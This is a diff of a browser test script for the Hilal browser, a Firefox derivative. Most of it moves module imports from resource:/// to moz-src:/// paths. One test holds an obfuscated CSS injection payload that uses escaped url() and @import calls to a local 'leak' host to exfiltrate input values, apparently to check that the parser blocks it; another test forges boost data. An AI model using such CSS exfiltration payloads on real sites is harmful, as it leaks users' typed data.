@@ -323,9 +323,9 @@ return result;
 # parser say whether any rule in it would load a resource.
 SHARED_BOOST_JS = r"""
 const { gHilalBoostsManager: mgr } = ChromeUtils.importESModule(
-  "resource:///modules/hilal/boosts/HilalBoostsManager.sys.mjs");
+  "moz-src:///browser/components/hilal/boosts/HilalBoostsManager.sys.mjs");
 const { nsHilalBoostStyles } = ChromeUtils.importESModule(
-  "resource:///modules/hilal/boosts/HilalBoostStyles.sys.mjs");
+  "moz-src:///browser/components/hilal/boosts/HilalBoostStyles.sys.mjs");
 const leak = "http://127.0.0.1:9/";
 const payload = {
   customCSS: `input[value^='a']{background:\\75 rl(${leak}a)} @\\69mport '${leak}b.css';`,
@@ -360,7 +360,7 @@ FORGED_BOOST_MESSAGES_JS = r"""
 const resolve = arguments[arguments.length - 1];
 (async () => {
   const { gHilalBoostsManager: mgr } = ChromeUtils.importESModule(
-    "resource:///modules/hilal/boosts/HilalBoostsManager.sys.mjs");
+    "moz-src:///browser/components/hilal/boosts/HilalBoostsManager.sys.mjs");
   const other = mgr.createNewBoost("forged.example");
   other.boostEntry.boostData.changeWasMade = true;
   mgr.saveBoostToStore(other);
@@ -472,7 +472,7 @@ ARC_IMPORT_JS = r"""
 const resolve = arguments[arguments.length - 1];
 (async () => {
   const { MigrationUtils } = ChromeUtils.importESModule("resource:///modules/MigrationUtils.sys.mjs");
-  const HilalArcSidebar = ChromeUtils.importESModule("resource:///modules/HilalArcSidebar.sys.mjs");
+  const HilalArcSidebar = ChromeUtils.importESModule("moz-src:///browser/components/hilal/HilalArcSidebar.sys.mjs");
   const { PlacesUtils } = ChromeUtils.importESModule("resource://gre/modules/PlacesUtils.sys.mjs");
   const mgr = gHilalWorkspaces;
   const root = PathUtils.join(PathUtils.tempDir, "hilal-arc-smoke-" + Date.now());
@@ -2624,7 +2624,7 @@ def main():
 
             // Boosts standalone dialog theme keeps opaque --hilal-segment in glass mode.
             const { gHilalBoostsManager } = ChromeUtils.importESModule(
-              'resource:///modules/hilal/boosts/HilalBoostsManager.sys.mjs'
+              'moz-src:///browser/components/hilal/boosts/HilalBoostsManager.sys.mjs'
             );
             const dummyDoc = document.implementation.createHTMLDocument('');
             gHilalBoostsManager.applyShellTheme(window, dummyDoc);
@@ -3156,7 +3156,7 @@ def main():
           const resolve = arguments[arguments.length - 1];
           (async () => {
             const {importBackgroundImage, resetSettings} =
-              ChromeUtils.importESModule("resource:///actors/HilalNewTabParent.sys.mjs");
+              ChromeUtils.importESModule("moz-src:///browser/components/hilal/actors/HilalNewTabParent.sys.mjs");
             const dir = PathUtils.join(PathUtils.profileDir, "hilal-newtab");
             const old = "background-101.jpg";
             await IOUtils.makeDirectory(dir, {ignoreExisting: true});
@@ -3179,7 +3179,7 @@ def main():
         # colors (grays only from a gray image), and a custom seed stays the
         # workspace's color when the workspaces are read back.
         seeds = m.script("""
-          const { extractSeedColors } = ChromeUtils.importESModule("resource:///actors/HilalNewTabParent.sys.mjs");
+          const { extractSeedColors } = ChromeUtils.importESModule("moz-src:///browser/components/hilal/actors/HilalNewTabParent.sys.mjs");
           const image = (...colors) => {
             const data = new Uint8ClampedArray(64 * 4 * colors.length);
             colors.forEach(([r, g, b], c) => {
@@ -3376,7 +3376,7 @@ def main():
               and layout["resetStart"] == ["back", "forward", "reload"], layout)
         # Unknown !words are not bangs and stay in the search (#45).
         bang_search = m.script(r"""
-          const { HilalBangs } = ChromeUtils.importESModule("resource:///modules/HilalBangs.sys.mjs");
+          const { HilalBangs } = ChromeUtils.importESModule("moz-src:///browser/components/hilal/HilalBangs.sys.mjs");
           const { UrlbarUtils } = ChromeUtils.importESModule("moz-src:///browser/components/urlbar/UrlbarUtils.sys.mjs");
           const { SearchService } = ChromeUtils.importESModule("moz-src:///toolkit/components/search/SearchService.sys.mjs");
           const engine = SearchService.defaultEngine;
@@ -4382,7 +4382,7 @@ def main():
           const resolve = arguments[arguments.length - 1];
           (async () => {
             const { gHilalBoostsManager: mgr } = ChromeUtils.importESModule(
-              "resource:///modules/hilal/boosts/HilalBoostsManager.sys.mjs");
+              "moz-src:///browser/components/hilal/boosts/HilalBoostsManager.sys.mjs");
             await mgr.ready;
             const sleep = ms => new Promise(r => setTimeout(r, ms));
             const until = async (test, ms = 5000) => {
@@ -4834,7 +4834,7 @@ def main():
             if state["platform"] in ("linux", "win"):
                 native_icons = m.script("""
                   const { ICON_VARIANTS } = ChromeUtils.importESModule(
-                    "resource:///modules/HilalIconManager.sys.mjs"
+                    "moz-src:///browser/components/hilal/HilalIconManager.sys.mjs"
                   );
                   const dir = Services.dirsvc.get("AChrom", Ci.nsIFile);
                   dir.append("icons");
@@ -5076,8 +5076,8 @@ def main():
               const sheets = [...(fdoc?.styleSheets ?? [])].map(s => s.href || '');
               const info = {
                 ready: !!fdoc,
-                hasHilalSettingsSheet: sheets.some(h => h.includes('hilal-settings.css')),
-                hasHilalTokensSheet: sheets.some(h => h.includes('hilal-m3-tokens.css')),
+                hasHilalSettingsSheet: sheets.some(h => h.includes('hilal/settings/settings.css')),
+                hasHilalTokensSheet: sheets.some(h => h.includes('hilal/theme/tokens.css')),
                 syncedPrimary: fdoc?.documentElement?.style?.getPropertyValue('--primary')?.trim() ||
                   (fdoc ? win.getComputedStyle(fdoc.documentElement).getPropertyValue('--primary').trim() : ''),
                 boxRadius: box ? parseFloat(win.getComputedStyle(box).borderTopLeftRadius) : 0,
